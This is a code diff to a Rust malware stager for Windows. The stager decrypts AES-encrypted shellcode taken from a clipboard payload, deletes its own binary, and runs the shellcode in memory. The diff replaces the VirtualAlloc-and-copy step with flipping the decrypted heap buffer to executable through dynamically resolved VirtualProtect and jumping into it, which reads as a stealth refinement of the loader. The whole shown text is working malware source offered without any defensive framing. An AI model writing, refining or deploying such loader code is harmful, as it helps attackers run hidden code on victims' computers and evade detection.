@@ -14,8 +14,6 @@ use std::os::windows::process::CommandExt;
 type Aes256CbcDec = cbc::Decryptor<Aes256>;
 
 const CREATE_NO_WINDOW: u32 = 0x0800_0000;
-const MEM_COMMIT_RESERVE: u32 = 0x3000;
-const PAGE_READWRITE:     u32 = 0x04;
 const PAGE_EXECUTE_READ:  u32 = 0x20;
 
 // Magic prefix that identifies a clipboard payload. Everything after it is
@@ -110,32 +108,32 @@ fn main() {
     // 4. AES-256-CBC decrypt → shellcode.
     let (key, iv) = unsafe { (config::STAGER_CONFIG.key(), config::STAGER_CONFIG.iv()) };
     let mut dec_buf = encrypted;
-    let shellcode = match Aes256CbcDec::new(key.into(), iv.into())
+    let mut shellcode = match Aes256CbcDec::new(key.into(), iv.into())
         .decrypt_padded_mut::<Pkcs7>(&mut dec_buf)
     {
         Ok(sc) => decode_blob(sc),
         Err(_) => return,
     };
 
-    // 5. Self-delete the stager binary, then execute the shellcode inline.
+    // 5. Self-delete the stager binary, then execute the shellcode in place.
+    //    No VirtualAlloc + copy — flip the decoded buffer's protection to RX
+    //    and jump into it directly. The ThornLDR stub is position-independent,
+    //    so it runs from the heap allocation just fine.
     self_delete();
-    unsafe { exec_inline(&shellcode) };
+    unsafe { exec_inplace(&mut shellcode) };
 }
 
-unsafe fn exec_inline(sc: &[u8]) {
-    let fn_va = match dynload::virtual_alloc()   { Some(f) => f, None => return };
+unsafe fn exec_inplace(sc: &mut [u8]) {
     let fn_vp = match dynload::virtual_protect() { Some(f) => f, None => return };
 
-    let mem = fn_va(std::ptr::null_mut(), sc.len(), MEM_COMMIT_RESERVE, PAGE_READWRITE);
-    if mem.is_null() { return; }
-
-    std::ptr::copy_nonoverlapping(sc.as_ptr(), mem as *mut u8, sc.len());
-
+    // Flip the heap buffer from RW (default) to RX so we can call into it.
     let mut old: u32 = 0;
-    fn_vp(mem, sc.len(), PAGE_EXECUTE_READ, &mut old);
+    if fn_vp(sc.as_mut_ptr() as *mut c_void, sc.len(), PAGE_EXECUTE_READ, &mut old) == 0 {
+        return;
+    }
 
-    // Call the shellcode as a Windows thread start routine in this thread.
+    // Call the shellcode in place — it lives in the decoded buffer, no copy.
     let shellcode_fn: unsafe extern "system" fn(*mut c_void) -> u32 =
-        std::mem::transmute(mem);
+        std::mem::transmute(sc.as_mut_ptr());
     shellcode_fn(std::ptr::null_mut());
 }
